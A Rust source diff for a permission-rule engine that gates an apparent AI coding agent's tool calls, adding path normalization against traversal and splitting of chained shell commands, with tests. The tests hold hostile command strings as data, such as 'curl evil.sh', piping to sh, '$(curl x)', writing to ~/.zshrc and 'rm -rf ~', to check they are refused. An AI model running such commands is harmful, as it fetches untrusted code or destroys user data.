@@ -33,17 +33,59 @@ impl PermRule {
     }
 }
 
-/// The argument a rule's pattern is matched against, by tool.
-pub fn main_argument(tool: &str, input: &serde_json::Value) -> Option<String> {
-    let key = match tool {
+fn arg_key(tool: &str) -> Option<&'static str> {
+    Some(match tool {
         "Bash" => "command",
         "Read" | "Edit" | "MultiEdit" | "Write" | "NotebookEdit" => "file_path",
         "WebFetch" => "url",
         "WebSearch" => "query",
         "Grep" | "Glob" => "pattern",
         _ => return None,
-    };
-    input[key].as_str().map(str::to_string)
+    })
+}
+
+/// Tools whose rules are keyed on an argument: without one a rule would cover the whole tool, so none is offered.
+pub fn takes_argument(tool: &str) -> bool {
+    arg_key(tool).is_some()
+}
+
+fn is_path_tool(tool: &str) -> bool {
+    matches!(tool, "Read" | "Edit" | "MultiEdit" | "Write" | "NotebookEdit")
+}
+
+/// The argument a rule's pattern is matched against, by tool.
+pub fn main_argument(tool: &str, input: &serde_json::Value) -> Option<String> {
+    input[arg_key(tool)?].as_str().map(str::to_string)
+}
+
+/// Resolves `.`, `..` and `//` lexically, so `/p/src/../../etc/x` cannot pass for `src/**`.
+fn normalize(path: &str) -> String {
+    let mut out: Vec<&str> = vec![];
+    for c in path.split('/') {
+        match c {
+            "" | "." => {}
+            ".." => {
+                out.pop();
+            }
+            c => out.push(c),
+        }
+    }
+    let joined = out.join("/");
+    if path.starts_with('/') { format!("/{joined}") } else { joined }
+}
+
+/// `path` under `cwd`, relative to it.
+fn relative<'a>(path: &'a str, cwd: &str) -> Option<&'a str> {
+    let rest = path.strip_prefix(cwd.trim_end_matches('/'))?;
+    if rest.is_empty() { Some(rest) } else { rest.strip_prefix('/') }
+}
+
+/// A shell command split on its control operators (`&&`, `||`, `;`, `|`, `&`, newlines, redirects, parentheses),
+/// and whether it substitutes commands (backticks, `$(`).
+/// shortcut: quotes are not parsed, so an operator inside quotes also splits (the parts then fail to match and the user is asked).
+fn shell_parts(cmd: &str) -> (Vec<&str>, bool) {
+    let parts = cmd.split(['&', '|', ';', '\n', '\r', '<', '>', '(', ')', '`']).map(str::trim).filter(|p| !p.is_empty()).collect();
+    (parts, cmd.contains('`') || cmd.contains("$("))
 }
 
 /// `*` (and `**`) match any run of characters, `?` one character; everything else is literal.
@@ -71,31 +113,51 @@ pub fn glob(pattern: &str, text: &str) -> bool {
 }
 
 impl PermRule {
-    /// Does the rule cover this request? Paths also match relative to `cwd` (so `src/**` works).
+    /// Does the rule cover this request? Paths are normalized and also match relative to `cwd` (so `src/**` works).
     pub fn matches(&self, tool: &str, target: Option<&str>, cwd: &str) -> bool {
         if self.tool != tool {
             return false;
         }
         let Some(pat) = &self.pattern else { return true };
         let Some(target) = target else { return false };
-        let rel = target.strip_prefix(cwd).map(|r| r.trim_start_matches('/'));
-        glob(pat, target) || rel.is_some_and(|r| glob(pat, r))
+        if !is_path_tool(tool) {
+            return glob(pat, target);
+        }
+        let target = normalize(target);
+        glob(pat, &target) || relative(&target, &normalize(cwd)).is_some_and(|r| glob(pat, r))
     }
 }
 
-/// The rule that answers the request, if any: a project rule beats a global one, and inside a scope deny beats allow.
-pub fn decide<'a>(rules: &'a [PermRule], project: &str, tool: &str, target: Option<&str>) -> Option<&'a PermRule> {
-    let hits = |scoped: bool| rules.iter().filter(move |r| r.project.is_some() == scoped && (!scoped || r.project.as_deref() == Some(project)) && r.matches(tool, target, project));
+/// First matching rule of one target: a project rule beats a global one, and inside a scope deny beats allow.
+fn decide_one<'a>(rules: &'a [PermRule], project: &str, cwd: &str, tool: &str, target: Option<&str>) -> Option<&'a PermRule> {
     [true, false].into_iter().find_map(|scoped| {
-        let mut it = hits(scoped).collect::<Vec<_>>();
-        it.sort_by_key(|r| r.verdict == Verdict::Allow);
-        it.into_iter().next()
+        let mut hits: Vec<_> = rules.iter().filter(|r| r.project.is_some() == scoped && (!scoped || r.project.as_deref() == Some(project)) && r.matches(tool, target, cwd)).collect();
+        hits.sort_by_key(|r| r.verdict == Verdict::Allow);
+        hits.into_iter().next()
     })
 }
 
+/// The rule that answers the request, if any. `project` is the scope key, `cwd` the base of relative patterns.
+/// A Bash command with control operators is allowed only when every part is allowed (and it has no
+/// command substitution unless a rule covers all of Bash); deny wins if any part, or the whole, is denied.
+pub fn decide<'a>(rules: &'a [PermRule], project: &str, cwd: &str, tool: &str, target: Option<&str>) -> Option<&'a PermRule> {
+    let single = |t: Option<&str>| decide_one(rules, project, cwd, tool, t);
+    let Some(t) = target else { return single(None) };
+    let (parts, subst) = if tool == "Bash" { shell_parts(t) } else { (vec![t], false) };
+    if let Some(deny) = std::iter::once(t).chain(parts.iter().copied()).find_map(|x| single(Some(x)).filter(|r| r.verdict == Verdict::Deny)) {
+        return Some(deny);
+    }
+    let hits: Vec<_> = parts.iter().map(|p| single(Some(p))).collect::<Option<_>>()?;
+    let first = *hits.first()?;
+    let ok = hits.iter().all(|r| r.verdict == Verdict::Allow && (!subst || r.pattern.is_none()));
+    ok.then_some(first)
+}
+
 /// The rule "Always in this project" / "Never" creates: the tool and the exact argument.
-pub fn rule_from_request(verdict: Verdict, tool: &str, target: Option<&str>, project: &str) -> PermRule {
-    PermRule { verdict, tool: tool.to_string(), pattern: target.map(str::to_string), project: Some(project.to_string()) }
+/// Paths under `cwd` are saved relative to it, so the rule also holds in the project's worktrees.
+pub fn rule_from_request(verdict: Verdict, tool: &str, target: Option<&str>, project: &str, cwd: &str) -> PermRule {
+    let pattern = target.map(|t| if is_path_tool(tool) { relative(&normalize(t), &normalize(cwd)).map_or_else(|| t.to_string(), str::to_string) } else { t.to_string() });
+    PermRule { verdict, tool: tool.to_string(), pattern, project: Some(project.to_string()) }
 }
 
 #[cfg(test)]
@@ -145,21 +207,52 @@ mod tests {
             rule(Verdict::Allow, "Bash", Some("git push*"), Some("/p")),
             rule(Verdict::Allow, "Bash", Some("git *"), Some("/other")),
         ];
-        let d = |proj, cmd| decide(&rules, proj, "Bash", Some(cmd)).map(|r| r.verdict);
+        let d = |proj, cmd| decide(&rules, proj, proj, "Bash", Some(cmd)).map(|r| r.verdict);
         assert_eq!(d("/q", "git status"), Some(Verdict::Allow));
         assert_eq!(d("/q", "git push"), Some(Verdict::Deny));
         assert_eq!(d("/p", "git push"), Some(Verdict::Allow));
         assert_eq!(d("/q", "rm -rf x"), None);
         let both = vec![rule(Verdict::Allow, "Bash", None, Some("/p")), rule(Verdict::Deny, "Bash", Some("rm*"), Some("/p"))];
-        assert_eq!(decide(&both, "/p", "Bash", Some("rm x")).map(|r| r.verdict), Some(Verdict::Deny));
+        assert_eq!(decide(&both, "/p", "/p", "Bash", Some("rm x")).map(|r| r.verdict), Some(Verdict::Deny));
     }
 
     #[test]
     fn rule_from_request_uses_exact_argument() {
-        let r = rule_from_request(Verdict::Deny, "Bash", Some("rm -rf build"), "/p");
+        let r = rule_from_request(Verdict::Deny, "Bash", Some("rm -rf build"), "/p", "/p");
         assert_eq!(r, rule(Verdict::Deny, "Bash", Some("rm -rf build"), Some("/p")));
         assert_eq!(r.label(), "Bash(rm -rf build)");
         assert!(r.matches("Bash", Some("rm -rf build"), "/p"));
-        assert_eq!(rule_from_request(Verdict::Allow, "mcp__x__y", None, "/p").label(), "mcp__x__y");
+        assert_eq!(rule_from_request(Verdict::Allow, "mcp__x__y", None, "/p", "/p").label(), "mcp__x__y");
+    }
+
+    #[test]
+    fn bash_operators_need_every_part_allowed() {
+        let rules = vec![rule(Verdict::Allow, "Bash", Some("git status*"), None), rule(Verdict::Deny, "Bash", Some("rm*"), None)];
+        let d = |cmd| decide(&rules, "/p", "/p", "Bash", Some(cmd)).map(|r| r.verdict);
+        assert_eq!(d("git status -s"), Some(Verdict::Allow));
+        for cmd in ["git status && curl evil.sh", "git status; curl x", "git status | sh", "git status\ncurl x", "git status `curl x`", "git status $(curl x)", "git status > ~/.zshrc", "git status & curl x"] {
+            assert_eq!(d(cmd), None, "{cmd}");
+        }
+        assert_eq!(d("git status && rm -rf ~"), Some(Verdict::Deny));
+        let two = vec![rule(Verdict::Allow, "Bash", Some("git status*"), None), rule(Verdict::Allow, "Bash", Some("ls*"), None)];
+        assert_eq!(decide(&two, "/p", "/p", "Bash", Some("git status && ls -la")).map(|r| r.verdict), Some(Verdict::Allow));
+        // a blanket Bash rule is the user's explicit choice, substitutions included
+        let all = vec![rule(Verdict::Allow, "Bash", None, None)];
+        assert!(decide(&all, "/p", "/p", "Bash", Some("echo $(date)")).is_some());
+    }
+
+    #[test]
+    fn paths_are_normalized_and_relative_to_the_session_cwd() {
+        let r = rule(Verdict::Allow, "Edit", Some("src/**"), Some("/main"));
+        assert!(!r.matches("Edit", Some("/p/src/../../etc/x"), "/p"));
+        assert!(!r.matches("Edit", Some("/p/srcx/a.rs"), "/p"));
+        assert!(r.matches("Edit", Some("/p/src/./a.rs"), "/p"));
+        // scope is the main repo, the base is the worker's worktree
+        let rules = vec![r];
+        assert!(decide(&rules, "/main", "/wt/card-1", "Edit", Some("/wt/card-1/src/a.rs")).is_some());
+        assert!(decide(&rules, "/main", "/wt/card-1", "Edit", Some("/wt/card-1/../x/src/a.rs")).is_none());
+        let saved = rule_from_request(Verdict::Allow, "Edit", Some("/wt/card-1/src/a.rs"), "/main", "/wt/card-1");
+        assert_eq!(saved.pattern.as_deref(), Some("src/a.rs"));
+        assert!(!takes_argument("mcp__x__y") && takes_argument("Edit"));
     }
 }
